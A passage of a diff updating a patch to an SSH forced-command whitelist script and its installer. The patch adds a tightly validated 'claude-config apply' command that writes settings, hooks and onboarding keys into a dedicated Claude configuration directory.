@@ -1,5 +1,5 @@
 diff --git a/docker/host-kit/host_exec.py b/docker/host-kit/host_exec.py
-index 1a30843..687485e 100755
+index 1a30843..cac9217 100755
 --- a/docker/host-kit/host_exec.py
 +++ b/docker/host-kit/host_exec.py
 @@ -20,7 +20,8 @@ the host (D-338): there is no command that changes it. Python 3.9 compatible (th
@@ -12,7 +12,32 @@ index 1a30843..687485e 100755
    claude agents --json [--all]
    claude -p --no-session-persistence --permission-mode dontAsk /usage
    claude -p --model haiku <only the flags usage_sampler.py / notify.py use>   (prompt on stdin)
-@@ -100,7 +101,7 @@ from typing import Any, Dict, List, NamedTuple, NoReturn, Optional, Tuple
+@@ -66,6 +67,18 @@ Allowed (exact shapes):
+   doc-files read <dir> <name>...
+                            JSON {name: text|null} of PROGRESS.md / GOALS.md / EXCEPTIONS.md / DECISIONS.md in
+                            a directory at or under an allowed root or the repo (regular files, <= 1 MB)
++  claude-config apply <config-id>
++                           stdin: a JSON spec (phase 5d X2, claude_home.py): whole-file writes of settings.json and CLAUDE.md
++                           into AFClaude's own config dir and of hooks/<name>.sh|.py (copies of the owner's guard hooks), a
++                           key-level merge into that dir's .claude.json (hasCompletedOnboarding, theme if none, the afclaude
++                           stdio MCP entry, hasTrustDialogAccepted of paths at or below a root) and the root's CLAUDE.md
++                           (only absent or carrying AFClaude's marker line). Only a host.json config_dirs id, never
++                           `default`; settings.json may carry only the AFClaude hook and permission shapes; every other
++                           path or key is a denial, checked in full before the first write; idempotent. JSON answer:
++                           what was created / updated / unchanged, with the sha256 of each file
++  claude-config auth-status <config-id>
++                           `claude auth status` with CLAUDE_CONFIG_DIR of that config dir (the login of AFClaude's own dir;
++                           the same id and path gates as apply; exit 124 after CHECK_TIMEOUT)
+   claude auth status       the login state (the host check); claude doctor: the settings check
+   tmux-check               creates and kills the tmux session afc-check (the host check)
+   df                       JSON of the free space under the Claude dir and the repo
+@@ -95,15 +108,15 @@ import subprocess
+ import sys
+ import tempfile
+ import time
+-from typing import Any, Dict, List, NamedTuple, NoReturn, Optional, Tuple
++from typing import Any, Dict, List, NamedTuple, NoReturn, Optional, Set, Tuple
+ 
  # The kit version: bumped with every change of the whitelist (a new command, a new shape) or of the
  # host.json format. host.py's HOST_KIT_VERSION is the same string (test_host_kit.py compares them) and
  # the container's host check calls `kit-version` against it.
@@ -20,8 +45,12 @@ index 1a30843..687485e 100755
 +HOST_KIT_VERSION = "9"
  CONFIG_FORMAT = 2
  # every command head the whitelist knows (the elif chain in main(); test_host_kit.py compares the two)
- COMMANDS = ("append-note", "claude", "claude-env", "clock", "df", "doc-files", "host-config", "ka_resume.sh",
-@@ -475,7 +476,7 @@ def check_ka_resume(args: List[str]) -> List[str]:
+-COMMANDS = ("append-note", "claude", "claude-env", "clock", "df", "doc-files", "host-config", "ka_resume.sh",
++COMMANDS = ("append-note", "claude", "claude-config", "claude-env", "clock", "df", "doc-files", "host-config", "ka_resume.sh",
+             "kill-claude", "kit-version", "proc-snapshot", "rc-send", "sessions", "tmux-capture", "tmux-check",
+             "subagent-meta", "tmux-clients", "tmux-has", "tmux-kill", "tmux-panes", "tmux-rename", "transcript-read",
+             "transcripts", "usage-cache")
+@@ -475,7 +488,7 @@ def check_ka_resume(args: List[str]) -> List[str]:
      """Deny a shape that is not ka_resume.sh's; -> the args with --cwd resolved (the path that was checked
      is the one used) or, when the caller gave none, the first root (the script's own default before
      host.json)."""
@@ -30,7 +59,7 @@ index 1a30843..687485e 100755
      i = 0
      seen: Dict[str, str] = {}
      out: List[str] = []
-@@ -504,6 +505,12 @@ def check_ka_resume(args: List[str]) -> List[str]:
+@@ -504,6 +517,12 @@ def check_ka_resume(args: List[str]) -> List[str]:
          deny("model")
      if "--name" in seen and not NAME.match(seen["--name"]):
          deny("name")
@@ -43,8 +72,513 @@ index 1a30843..687485e 100755
      return out + ["--cwd", cwd]
  
  
+@@ -865,6 +884,328 @@ def tmux_check() -> int:
+     return 0
+ 
+ 
++# ------------------------------------------------------------------ claude-config apply (phase 5d X2, kit version 9)
++
++CONFIG_STDIN_MAX = 4 * 1024 * 1024                          # bytes of one apply spec
++CONFIG_FILE_MAX = 512 * 1024                                # bytes of one file in it
++CONFIG_FILES = ("settings.json", "CLAUDE.md")               # the whole-file writes of the config dir itself (besides hooks/)
++CONFIG_HOOKS = "hooks"
++CLAUDE_JSON = ".claude.json"
++HOOK_NAME = re.compile(r"^[A-Za-z0-9][A-Za-z0-9._-]{0,63}\.(sh|py)\Z")
++ROOT_FILE = "CLAUDE.md"                                     # the only file written into a root
++ROOT_MARKER = "<!-- afclaude:claude_home -->"               # first line of every CLAUDE.md the apply writes: a file without it is not ours
++CLAUDE_JSON_KEYS = ("hasCompletedOnboarding", "theme", "mcpServers", "projects")   # the key-level merges of .claude.json
++SETTINGS_KEYS = ("hooks", "permissions", "cleanupPeriodDays")
++SETTINGS_EVENTS = ("SessionStart", "UserPromptSubmit", "PreToolUse")
++# a hook command is the host wrapper's `afclaude hook ...` or a script of the config dir's own hooks/ (the owner's guard
++# hooks, copied in), named by the session's own CLAUDE_CONFIG_DIR: nothing else runs from this settings.json
++HOOK_WRAPPER_CMD = re.compile(r"^afclaude hook (session-rules (manager|afclaude)|delegation-reminder)\Z")
++HOOK_SCRIPT_CMD = re.compile(r'^(bash|sh|python3) "\$CLAUDE_CONFIG_DIR/hooks/([A-Za-z0-9][A-Za-z0-9._-]{0,63}\.(sh|py))"\Z')
++ALLOW_RULE = re.compile(r"^(mcp__afclaude|Bash\(afclaude (tasks|usage-report|keepalive --decide|keepalive --run-stopped):\*\)"
++                        r"|Bash\(claude agents:\*\))\Z")
++MCP_AFCLAUDE = {"type": "stdio", "command": "afclaude", "args": ["mcp", "stdio"], "env": {}}   # `claude mcp add --scope user afclaude -- afclaude mcp stdio`
++THEME = re.compile(r"^[a-z][a-z-]{0,31}\Z")
++
++
++def config_apply_target(ident: str) -> str:
++    """The resolved dir of the config id `apply` writes: a host.json config_dirs entry (never `default`: the owner's
++    own ~/.claude is not edited), not the default dir by another name, not inside the data directory, at or below an
++    allowed root. The dir itself may be missing (apply makes it)."""
++    if ident == "default":
++        deny("claude-config apply: the default config dir is never written")
++    real = os.path.realpath(config_dir(ident))
++    if real in (os.path.realpath(os.path.join(HOME, ".claude")), os.path.realpath(HOME)):
++        deny("claude-config apply: the default config dir is never written")
++    if inside(real, os.path.realpath(cfg().data)):
++        deny("claude-config apply: inside the data directory")
++    if root_of(real) is None:
++        deny("claude-config apply: the config dir is not at or below an allowed root")
++    return real
++
++
++def _json_obj(v: Any, what: str) -> Dict[str, Any]:
++    if not isinstance(v, dict):
++        deny(f"claude-config apply: {what} must be an object")
++    return v
++
++
++def _text(v: Any, what: str) -> str:
++    if not isinstance(v, str) or "\0" in v or len(v.encode("utf-8")) > CONFIG_FILE_MAX:
++        deny(f"claude-config apply: {what} must be text of at most {CONFIG_FILE_MAX} bytes")
++    return v
++
++
++def check_settings(text: str, hook_names: Set[str]) -> None:
++    """settings.json: an object with only SETTINGS_KEYS; permissions only `allow` rules of ALLOW_RULE's shapes; hooks only
++    SETTINGS_EVENTS with commands of HOOK_WRAPPER_CMD / HOOK_SCRIPT_CMD shape, a script naming one of `hook_names` (the
++    hooks this call writes or the dir already has)."""
++    try:
++        d = json.loads(text)
++    except ValueError:
++        deny("claude-config apply: settings.json is not JSON")
++    d = _json_obj(d, "settings.json")
++    if not set(d) <= set(SETTINGS_KEYS):
++        deny(f"claude-config apply: settings.json key {sorted(set(d) - set(SETTINGS_KEYS))[0]!r} is not allowed")
++    days = d.get("cleanupPeriodDays", 90)
++    if isinstance(days, bool) or not isinstance(days, int) or not 30 <= days <= 3650:
++        deny("claude-config apply: cleanupPeriodDays must be an integer 30..3650")
++    perms = _json_obj(d.get("permissions", {}), "permissions")
++    allow = perms.get("allow", [])
++    if set(perms) - {"allow"} or not isinstance(allow, list) or not all(isinstance(r, str) and ALLOW_RULE.match(r) for r in allow):
++        deny("claude-config apply: permissions may hold only allow rules of the AFClaude shapes")
++    hooks = _json_obj(d.get("hooks", {}), "hooks")
++    if not set(hooks) <= set(SETTINGS_EVENTS):
++        deny(f"claude-config apply: hook event {sorted(set(hooks) - set(SETTINGS_EVENTS))[0]!r} is not allowed")
++    for groups in hooks.values():
++        if not isinstance(groups, list):
++            deny("claude-config apply: hooks must be lists")
++        for g in groups:
++            g = _json_obj(g, "a hook group")
++            if not isinstance(g.get("hooks"), list):
++                deny("claude-config apply: a hook group needs a hooks list")
++            for h in g["hooks"]:
++                h = _json_obj(h, "a hook")
++                cmd = h.get("command")
++                m = HOOK_SCRIPT_CMD.match(cmd) if isinstance(cmd, str) else None
++                if h.get("type") != "command" or not isinstance(cmd, str) or not (
++                        HOOK_WRAPPER_CMD.match(cmd) or (m is not None and m.group(2) in hook_names)):
++                    deny(f"claude-config apply: hook command {str(cmd)[:80]!r} is not one the AFClaude config may run")
++
++
++def merge_claude_json(old: Dict[str, Any], want: Dict[str, Any], roots: List[str]) -> Dict[str, Any]:
++    """The key-level merge into a config dir's .claude.json: hasCompletedOnboarding true; theme only when the file has
++    none; mcpServers.afclaude exactly MCP_AFCLAUDE; projects[<path>].hasTrustDialogAccepted true for absolute paths at or
++    below an allowed root. Every other key of the file stays as it is; any other key in `want` is a denial."""
++    if not set(want) <= set(CLAUDE_JSON_KEYS):
++        deny(f"claude-config apply: .claude.json key {sorted(set(want) - set(CLAUDE_JSON_KEYS))[0]!r} is not allowed")
++    new = dict(old)
++    if "hasCompletedOnboarding" in want:
++        if want["hasCompletedOnboarding"] is not True:
++            deny("claude-config apply: hasCompletedOnboarding can only be set to true")
++        new["hasCompletedOnboarding"] = True
++    if "theme" in want:
++        if not isinstance(want["theme"], str) or not THEME.match(want["theme"]):
++            deny("claude-config apply: theme")
++        new.setdefault("theme", want["theme"])
++    if "mcpServers" in want:
++        if _json_obj(want["mcpServers"], "mcpServers") != {"afclaude": MCP_AFCLAUDE}:
++            deny("claude-config apply: mcpServers may hold only the afclaude stdio entry")
++        servers = dict(_json_obj(new.get("mcpServers", {}), "mcpServers in the file"))
++        servers["afclaude"] = dict(MCP_AFCLAUDE)
++        new["mcpServers"] = servers
++    if "projects" in want:
++        projects = dict(_json_obj(new.get("projects", {}), "projects in the file"))
++        for path, entry in _json_obj(want["projects"], "projects").items():
++            if _json_obj(entry, "a projects entry") != {"hasTrustDialogAccepted": True}:
++                deny("claude-config apply: a projects entry may hold only hasTrustDialogAccepted true")
++            if not path.startswith("/") or os.path.normpath(path) != path or "\0" in path or not any(
++                    inside(path, os.path.realpath(r)) for r in roots) or inside(os.path.realpath(path), os.path.realpath(cfg().data)):
++                deny("claude-config apply: a trusted path must be at or below an allowed root, normalised")
++            cur = dict(_json_obj(projects.get(path, {}), "a projects entry in the file"))
++            cur["hasTrustDialogAccepted"] = True
++            projects[path] = cur
++        new["projects"] = projects
++    return new
++
++
++def _open_dir(path: str, create: bool, strict: bool = True) -> int:
++    """An fd of the directory `path` (resolved already): not a link, this user's, and with `strict` not writable by group
++    or other (AFClaude's own config dir; a working root may be group-writable); made (0700) when missing and `create`."""
++    try:
++        try:
++            fd = os.open(path, os.O_RDONLY | os.O_DIRECTORY | os.O_NOFOLLOW)
++        except FileNotFoundError:
++            if not create:
++                raise
++            os.mkdir(path, 0o700)
++            fd = os.open(path, os.O_RDONLY | os.O_DIRECTORY | os.O_NOFOLLOW)
++    except OSError as e:
++        deny(f"claude-config apply: {os.path.basename(path)}: {e.strerror}")
++    st = os.fstat(fd)
++    if st.st_uid != os.getuid() or (strict and st.st_mode & 0o022):
++        os.close(fd)
++        deny(f"claude-config apply: {os.path.basename(path)} must be this user's" + (" and not writable by others" if strict else ""))
++    return fd
++
++
++def _sub_dir(dfd: int, name: str) -> int:
++    try:
++        try:
++            fd = os.open(name, os.O_RDONLY | os.O_DIRECTORY | os.O_NOFOLLOW, dir_fd=dfd)
++        except FileNotFoundError:
++            os.mkdir(name, 0o700, dir_fd=dfd)
++            fd = os.open(name, os.O_RDONLY | os.O_DIRECTORY | os.O_NOFOLLOW, dir_fd=dfd)
++    except OSError as e:
++        deny(f"claude-config apply: {name}: {e.strerror}")
++    return fd
++
++
++def _read_in(dfd: int, name: str) -> Optional[bytes]:
++    """The regular file `name` in the dir, None when missing; a link or anything else is a denial."""
++    try:
++        fd = os.open(name, os.O_RDONLY | os.O_NOFOLLOW | os.O_NONBLOCK, dir_fd=dfd)
++    except FileNotFoundError:
++        return None
++    except OSError as e:
++        deny(f"claude-config apply: {name}: {e.strerror}")
++    try:
++        st = os.fstat(fd)
++        if not stat.S_ISREG(st.st_mode) or st.st_size > CONFIG_FILE_MAX * 8:
++            deny(f"claude-config apply: {name} is not a regular file of a size apply reads")
++        with os.fdopen(fd, "rb", closefd=False) as fh:
++            return fh.read()
++    finally:
++        os.close(fd)
++
++
++def _put(dfd: int, name: str, data: bytes, mode: int) -> str:
++    """Write `data` as the file `name` (atomic: a temp file, then rename), unless it already holds exactly that with
++    that mode. -> created | updated | unchanged."""
++    old = _read_in(dfd, name)
++    if old is not None:
++        if old == data and stat.S_IMODE(os.stat(name, dir_fd=dfd, follow_symlinks=False).st_mode) == mode:
++            return "unchanged"
++    tmp = f".{name}.afc-{os.getpid()}"
++    try:
++        fd = os.open(tmp, os.O_WRONLY | os.O_CREAT | os.O_EXCL | os.O_NOFOLLOW, 0o600, dir_fd=dfd)
++        with os.fdopen(fd, "wb") as fh:
++            fh.write(data)
++            fh.flush()
++            os.fsync(fh.fileno())
++            os.fchmod(fh.fileno(), mode)
++        os.rename(tmp, name, src_dir_fd=dfd, dst_dir_fd=dfd)
++    except OSError as e:
++        try:
++            os.unlink(tmp, dir_fd=dfd)
++        except OSError:
++            pass
++        deny(f"claude-config apply: {name}: {e.strerror}")
++    return "created" if old is None else "updated"
++
++
++def claude_config_apply(args: List[str], raw: bytes) -> str:
++    """`claude-config apply <config-id>`, spec on stdin (JSON, version 1):
++      config_files {settings.json, CLAUDE.md: text}     whole-file writes into the config dir
++      hooks {<name>.sh|.py: base64}                     whole-file copies into <config dir>/hooks/ (mode 0755)
++      claude_json {hasCompletedOnboarding, theme, mcpServers.afclaude, projects[<path>].hasTrustDialogAccepted}
++                                                        key-level merges into <config dir>/.claude.json (mode 0600)
++      root {index, files {CLAUDE.md: text}}             the root's CLAUDE.md (only when absent or carrying ROOT_MARKER)
++    Everything else is a denial, checked in full before the first write. Idempotent: a second call with the same spec
++    writes nothing. -> JSON {config, results: {<path>: created|updated|unchanged}, sha256: {<path>: hex}}."""
++    if len(args) != 2 or args[0] != "apply" or not CONFIG_ID.match(args[1]):
++        deny("claude-config: shape")
++    if len(raw) > CONFIG_STDIN_MAX:
++        deny("claude-config apply: spec too large")
++    try:
++        spec = json.loads(raw.decode("utf-8"))
++    except (ValueError, UnicodeDecodeError):
++        deny("claude-config apply: the spec is not JSON")
++    spec = _json_obj(spec, "the spec")
++    if spec.get("version") != 1 or isinstance(spec.get("version"), bool) or not set(spec) <= {
++            "version", "config_files", "hooks", "claude_json", "root"}:
++        deny("claude-config apply: the spec must be version 1 with config_files, hooks, claude_json and root only")
++    target = config_apply_target(args[1])
++    files = _json_obj(spec.get("config_files", {}), "config_files")
++    if not set(files) <= set(CONFIG_FILES):
++        deny(f"claude-config apply: config file {sorted(set(files) - set(CONFIG_FILES))[0]!r} is not one apply writes")
++    texts = {n: _text(t, n) for n, t in files.items()}
++    hooks_in = _json_obj(spec.get("hooks", {}), "hooks")
++    hooks: Dict[str, bytes] = {}
++    for name, b64 in hooks_in.items():
++        if not HOOK_NAME.match(name) or not isinstance(b64, str):
++            deny(f"claude-config apply: hook name {str(name)[:40]!r}")
++        try:
++            hooks[name] = base64.b64decode(b64, validate=True)
++        except ValueError:
++            deny("claude-config apply: a hook is not base64")
++        if len(hooks[name]) > CONFIG_FILE_MAX or not hooks[name]:
++            deny("claude-config apply: a hook is empty or too large")
++    existing_hooks: Set[str] = set()
++    try:
++        existing_hooks = {n for n in os.listdir(os.path.join(target, CONFIG_HOOKS)) if HOOK_NAME.match(n)}
++    except OSError:
++        pass
++    if "settings.json" in texts:
++        check_settings(texts["settings.json"], set(hooks) | existing_hooks)
++    for n in ("CLAUDE.md",):
++        if n in texts and texts[n].split("\n", 1)[0] != ROOT_MARKER:
++            deny(f"claude-config apply: {n} must start with the AFClaude marker line")
++    want_json = _json_obj(spec.get("claude_json", {}), "claude_json")
++    merge_claude_json({}, want_json, [os.path.realpath(r) for r in cfg().roots])     # the same checks as the write's, before it
++    root_spec = _json_obj(spec.get("root", {}), "root")
++    root_dir: Optional[str] = None
++    root_text: Optional[str] = None
++    if root_spec:
++        idx = root_spec.get("index")
++        rfiles = _json_obj(root_spec.get("files", {}), "root files")
++        if set(root_spec) != {"index", "files"} or isinstance(idx, bool) or not isinstance(idx, int) \
++                or not 0 <= idx < len(cfg().roots) or set(rfiles) != {ROOT_FILE}:
++            deny("claude-config apply: root must be {index, files: {CLAUDE.md}} naming one of host.json's roots")
++        root_dir = os.path.realpath(cfg().roots[idx])
++        if inside(root_dir, os.path.realpath(cfg().data)):
++            deny("claude-config apply: the root is inside the data directory")
++        root_text = _text(rfiles[ROOT_FILE], "the root's CLAUDE.md")
++        if root_text.split("\n", 1)[0] != ROOT_MARKER:
++            deny("claude-config apply: the root's CLAUDE.md must start with the AFClaude marker line")
++    roots = [os.path.realpath(r) for r in cfg().roots]
++    rfd = -1
++    if root_dir is not None:
++        rfd = _open_dir(root_dir, False, False)
++        have = _read_in(rfd, ROOT_FILE)
++        if have is not None and have.decode("utf-8", "replace").split("\n", 1)[0] != ROOT_MARKER:
++            os.close(rfd)
++            deny("claude-config apply: the root has a CLAUDE.md that is not AFClaude's (no marker line): not overwritten")
++    # --- every check above ran: the writes
++    results: Dict[str, str] = {}
++    sums: Dict[str, str] = {}
++    try:
++        return _apply_writes(target, texts, hooks, want_json, roots, rfd, root_text, args[1])
++    finally:
++        if rfd >= 0:
++            os.close(rfd)
++
++
++def _apply_writes(target: str, texts: Dict[str, str], hooks: Dict[str, bytes], want_json: Dict[str, Any], roots: List[str],
++                  rfd: int, root_text: Optional[str], ident: str) -> str:
++    results: Dict[str, str] = {}
++    sums: Dict[str, str] = {}
++    dfd = _open_dir(target, True)
++    try:
++        for name, text in texts.items():
++            data = text.encode("utf-8")
++            results[name] = _put(dfd, name, data, 0o644)
++            sums[name] = hashlib.sha256(data).hexdigest()
++        if hooks:
++            hfd = _sub_dir(dfd, CONFIG_HOOKS)
++            try:
++                for name, data in sorted(hooks.items()):
++                    results[f"{CONFIG_HOOKS}/{name}"] = _put(hfd, name, data, 0o755)
++                    sums[f"{CONFIG_HOOKS}/{name}"] = hashlib.sha256(data).hexdigest()
++            finally:
++                os.close(hfd)
++        if want_json:
++            old_raw = _read_in(dfd, CLAUDE_JSON)
++            try:
++                old = json.loads(old_raw.decode("utf-8")) if old_raw is not None else {}
++            except (ValueError, UnicodeDecodeError):
++                deny("claude-config apply: the dir's .claude.json is not JSON: not touched")
++            new = merge_claude_json(_json_obj(old, ".claude.json"), want_json, roots)
++            data = (json.dumps(new, indent=2) + "\n").encode("utf-8")
++            if old_raw is not None and json.loads(old_raw.decode("utf-8")) == new:
++                results[CLAUDE_JSON] = "unchanged"
++                data = old_raw
++            else:
++                results[CLAUDE_JSON] = _put(dfd, CLAUDE_JSON, data, 0o600)
++            sums[CLAUDE_JSON] = hashlib.sha256(data).hexdigest()
++    finally:
++        os.close(dfd)
++    if rfd >= 0 and root_text is not None:
++        data = root_text.encode("utf-8")
++        results["root/" + ROOT_FILE] = _put(rfd, ROOT_FILE, data, 0o644)
++        sums["root/" + ROOT_FILE] = hashlib.sha256(data).hexdigest()
++    return json.dumps({"config": ident, "results": results, "sha256": sums}, sort_keys=True) + "\n"
++
++
+ def main() -> int:
+     config = cfg()          # first: no host.json (or a malformed one) refuses every command
+     raw = os.environ.get("SSH_ORIGINAL_COMMAND", "")
+@@ -993,6 +1334,19 @@ def main() -> int:
+         emit(doc_files_json(args))
+         log(f"OK doc-files {' '.join(args[2:])}")
+         return 0
++    elif head == "claude-config" and len(args) == 2 and args[0] == "auth-status" and CONFIG_ID.match(args[1]):
++        # `claude auth status` for AFClaude's own config dir (the owner's login line is printed by setup): the same gates as apply
++        auth_env = dict(ENV, CLAUDE_CONFIG_DIR=config_apply_target(args[1]))
++        log(f"OK claude-config auth-status {args[1]}")
++        try:
++            return subprocess.run([config.claude, "auth", "status"], env=auth_env, cwd=safe_cwd(), stdin=subprocess.DEVNULL,
++                                  timeout=CHECK_TIMEOUT).returncode
++        except subprocess.TimeoutExpired:
++            return 124
++    elif head == "claude-config" and args[:1] == ["apply"]:
++        emit(claude_config_apply(args, sys.stdin.buffer.read(CONFIG_STDIN_MAX + 1)[:CONFIG_STDIN_MAX + 1]))
++        log(f"OK claude-config {' '.join(args)}")
++        return 0
+     elif head == "df" and not args:
+         emit(df_json())
+         log("OK df")
+@@ -1026,6 +1380,23 @@ def main() -> int:
+         return 124
+ 
+ 
++AFCLAUDE_CONFIG_ID = "afclaude"                              # the config_dirs id of AFClaude's own Claude config dir (install --claude-config-dir)
++
++
++def own_config_dir(path: str, roots: List[str]) -> str:
++    """The install's `--claude-config-dir`: AFClaude's own Claude config dir, an absolute path strictly below one of
++    the roots (its settings and hooks are run on the host), never the default dir or a dir that contains it. The dir may
++    not exist yet (`claude-config apply` makes it)."""
++    path = _abs_path(path, "the Claude config dir")
++    real = os.path.realpath(path)
++    home_claude = os.path.realpath(os.path.join(HOME, ".claude"))
++    if inside(home_claude, real) or inside(real, home_claude):
++        raise ConfigError(f"{path} is, contains or is inside the default Claude dir {home_claude}")
++    if not any(real != os.path.realpath(r) and inside(real, os.path.realpath(r)) for r in roots):
++        raise ConfigError(f"{path} is not below one of the roots {roots}")
++    return path
++
++
+ def install_args(argv: List[str]) -> int:
+     """What this file does when it is run from a shell, with arguments (sshd's forced command never has any,
+     and when the client sent a command SSH_ORIGINAL_COMMAND is set, which refuses all of these: FORCED; an
+@@ -1033,7 +1404,11 @@ def install_args(argv: List[str]) -> int:
+       --print-version
+       --check-config <host.json> [--data DIR]   (exit 0 when it passes load_config, else 1 with the reason;
+                                                  with --data also when it names that data directory)
+-      --write-config <host.json> --root DIR... --repo DIR --claude FILE --data DIR   (a new file; never overwrites)
++      --write-config <host.json> --root DIR... --repo DIR --claude FILE --data DIR [--claude-config-dir DIR]
++                                                (a new file; never overwrites; --claude-config-dir: AFClaude's own Claude
++                                                config dir, host.json's config_dirs `afclaude`, below a root)
++      --set-config-dir <host.json> DIR          (rewrites an existing host.json with config_dirs `afclaude` = DIR and every
++                                                other key as it is; the install's `--claude-config-dir` on a kept file)
+       --run <command>                           (tests: main() with <command> as the client's command)"""
+     if FORCED:
+         deny("install mode over ssh")
+@@ -1055,9 +1430,9 @@ def install_args(argv: List[str]) -> int:
+         opts: Dict[str, str] = {}
+         rest = argv[2:]
+         while rest:
+-            if len(rest) < 2 or rest[0] not in ("--root", "--repo", "--claude", "--data"):
+-                print("usage: --write-config FILE --root DIR [--root DIR...] --repo DIR --claude FILE --data DIR",
+-                      file=sys.stderr)
++            if len(rest) < 2 or rest[0] not in ("--root", "--repo", "--claude", "--data", "--claude-config-dir"):
++                print("usage: --write-config FILE --root DIR [--root DIR...] --repo DIR --claude FILE --data DIR "
++                      "[--claude-config-dir DIR]", file=sys.stderr)
+                 return 2
+             if rest[0] == "--root":
+                 roots.append(rest[1])
+@@ -1071,6 +1446,8 @@ def install_args(argv: List[str]) -> int:
+                 raise ConfigError("--repo, --claude and --data are required")
+             new = Config([_owned_dir(r) for r in roots], _owned_dir(opts["--repo"]),
+                          _abs_path(opts["--claude"], "claude"), _owned_dir(opts["--data"]))
++            if "--claude-config-dir" in opts:
++                new = new._replace(config_dirs=((AFCLAUDE_CONFIG_ID, own_config_dir(opts["--claude-config-dir"], new.roots)),))
+             if not os.access(new.claude, os.X_OK):
+                 raise ConfigError(f"{new.claude} is not executable")
+             parse_config(config_text(new))
+@@ -1080,10 +1457,23 @@ def install_args(argv: List[str]) -> int:
+             print(f"host_exec.py: {e}", file=sys.stderr)
+             return 1
+         return 0
++    if len(argv) == 3 and argv[0] == "--set-config-dir":
++        try:
++            old = load_config(argv[1])                 # a valid file of this user, or nothing is touched
++            dirs = dict(old.config_dirs)
++            dirs[AFCLAUDE_CONFIG_ID] = own_config_dir(argv[2], old.roots)
++            new = old._replace(config_dirs=tuple(sorted(dirs.items())))
++            check_outside_data(new)
++            write_config(argv[1], new)
++            load_config(argv[1])
++        except ConfigError as e:
++            print(f"host_exec.py: {e}", file=sys.stderr)
++            return 1
++        return 0
+     if len(argv) == 2 and argv[0] == "--run":
+         os.environ["SSH_ORIGINAL_COMMAND"] = argv[1]
+         return main()
+-    print("usage: host_exec.py --print-version | --check-config FILE [--data DIR] | --write-config ... | --run CMD",
++    print("usage: host_exec.py --print-version | --check-config FILE [--data DIR] | --write-config ... | --set-config-dir FILE DIR | --run CMD",
+           file=sys.stderr)
+     return 2
+ 
+diff --git a/docker/install_host_bridge.sh b/docker/install_host_bridge.sh
+index 47902c2..b65848e 100755
+--- a/docker/install_host_bridge.sh
++++ b/docker/install_host_bridge.sh
+@@ -5,6 +5,7 @@
+ # no command that changes it.
+ #
+ #   docker/install_host_bridge.sh --root DIR [--root DIR ...] [--data DIR] [--from CIDR] [--claude FILE] [--bin DIR]
++#                                   [--claude-config-dir DIR]
+ #     --root    an allowed root (a launch's cwd must be inside one); at least one; only used when
+ #               host.json does not exist yet (to change it, delete the file and run the install again)
+ #     --data    the data directory the container mounts read-write (default: <checkout>/data); a copy of the
+@@ -14,6 +15,10 @@
+ #               (default $AFCLAUDE_BRIDGE_FROM or 172.28.0.0/24, compose's AFCLAUDE_SUBNET)
+ #     --claude  the Claude binary (default ~/.local/bin/claude)
+ #     --bin     where the `afclaude` wrapper is linked (default ~/.local/bin; put it on PATH)
++#     --claude-config-dir  AFClaude's own Claude config dir (phase 5d X2; <working root>/.claude-afclaude): written into host.json
++#               as config_dirs `afclaude` (a new file, or an existing one: its other keys stay). It must be below one of the
++#               roots, and is the one dir `claude-config apply` writes and `ka_resume.sh --config-dir` may name. The dir
++#               itself need not exist yet (`afclaude setup` makes it). Not given: host.json is kept as it is
+ #
+ # What it does, in this order (docs/phase5b_plan.md §3.2):
+ #   1. copies the kit (host_exec.py, ka_resume.sh, and docker/host-kit/afclaude_host.py as `afclaude`, the
+@@ -39,7 +44,7 @@ set -Eeuo pipefail
+ 
+ DIR="$(cd "$(dirname "$0")" && pwd)"
+ REPO="$(dirname "$DIR")"
+-ROOTS=(); DATA="$REPO/data"; FROM="${AFCLAUDE_BRIDGE_FROM:-172.28.0.0/24}"; CLAUDE_BIN="$HOME/.local/bin/claude"; BINDIR="$HOME/.local/bin"
++CCD=""; ROOTS=(); DATA="$REPO/data"; FROM="${AFCLAUDE_BRIDGE_FROM:-172.28.0.0/24}"; CLAUDE_BIN="$HOME/.local/bin/claude"; BINDIR="$HOME/.local/bin"
+ KEEP_BACKUPS=10
+ die() { echo "install_host_bridge: $*" >&2; exit 1; }
+ while [ $# -gt 0 ]; do
+@@ -49,11 +54,13 @@ while [ $# -gt 0 ]; do
+     --from) [ $# -ge 2 ] || die "--from needs a network"; FROM="$2"; shift 2;;
+     --claude) [ $# -ge 2 ] || die "--claude needs a file"; CLAUDE_BIN="$2"; shift 2;;
+     --bin) [ $# -ge 2 ] || die "--bin needs a directory"; BINDIR="$2"; shift 2;;
++    --claude-config-dir) [ $# -ge 2 ] || die "--claude-config-dir needs a directory"; CCD="$2"; shift 2;;
+     -h|--help) sed -n '2,/^set -Eeuo/p' "$0" | sed '$d'; exit 0;;
+     *) die "unknown argument $1 (see --help)";;
+   esac
+ done
+ [[ "$FROM" =~ ^[0-9A-Fa-f:.,/!-]+$ ]] || die "--from: only addresses and networks (no wildcards: '*' or '?' would let any host connect), got '$FROM'"
++[ -z "$CCD" ] || [[ "$CCD" == /* ]] || die "--claude-config-dir must be an absolute path"
+ [[ "$DATA" == /* && "$CLAUDE_BIN" == /* && "$BINDIR" == /* ]] || die "--data, --claude and --bin must be absolute paths"
+ SHARE="${XDG_DATA_HOME:-$HOME/.local/share}"
+ [[ "$SHARE" == /* ]] || die "the share directory '$SHARE' is not absolute"
+@@ -179,10 +186,13 @@ mkdir -p "$DATA"
+ if [ -e "$HOSTJSON" ] || [ -L "$HOSTJSON" ]; then
+   python3 "$SRC_EXEC" --check-config "$HOSTJSON" --data "$DATA" || die "$HOSTJSON exists and is not valid for this install: fix or delete it, then run the install again"
+   echo "host.json kept: $HOSTJSON"
++  # the key goes in after the new kit is the current one (below), so a failed install leaves the old kit its old file
++  SET_CCD="$CCD"
+ else
+   [ "${#ROOTS[@]}" -ge 1 ] || die "no host.json yet: give the allowed root(s) with --root DIR"
+   args=(--write-config "$HOSTJSON" --repo "$REPO" --claude "$CLAUDE_BIN" --data "$DATA")
+   for r in "${ROOTS[@]}"; do args+=(--root "$r"); done
++  [ -z "$CCD" ] || args+=(--claude-config-dir "$CCD")
+   python3 "$SRC_EXEC" "${args[@]}" || die "could not write $HOSTJSON"
+   echo "host.json written: $HOSTJSON"
+ fi
+@@ -243,6 +253,11 @@ selftest "$KITS/current" || die "the kit behind the current link fails its self-
+ echo "  authorized_keys line: OK"
+ [ "$(readlink "$BIN_LINK")" = "$KITS/current/afclaude" ] && [ -x "$BIN_LINK" ] || die "$BIN_LINK does not lead to the installed wrapper"
+ echo "  wrapper link: OK"
++if [ -n "${SET_CCD:-}" ]; then
